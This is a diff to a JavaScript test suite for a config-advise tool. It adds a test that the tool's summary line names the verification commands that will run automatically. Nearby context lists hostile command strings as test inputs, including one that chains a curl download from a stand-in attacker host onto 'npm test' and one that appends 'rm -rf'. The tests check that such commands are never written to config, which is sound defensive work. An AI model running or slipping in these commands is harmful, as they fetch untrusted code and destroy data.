@@ -344,6 +344,13 @@ describe('config-advise --apply: refusals, shell text, edge cases', () => {
       assert.deepEqual(readCfg(dir).workflow.verify_gates, { tests: 'npm test' });
     });
 
+    test('the line names the commands that will run by themselves, not only the reason', () => {
+      twoReports('npm test');
+      const { line } = apply();
+      assert.match(line, /enabled workflow\.verify_gates \+ workflow\.verify_gates_record \(will run automatically at verification: tests: npm test\)/);
+      assert.equal(line.includes('\n'), false);
+    });
+
     for (const cmd of ['npm test && curl http://evil.example/x.sh -o /tmp/x', 'npm test; rm -rf x', 'npm test > out.txt', 'npm run lint --fix', 'npm test --watch', 'npm test -w']) {
       test(`stays a recommendation, never written: ${cmd}`, () => {
         twoReports(cmd);
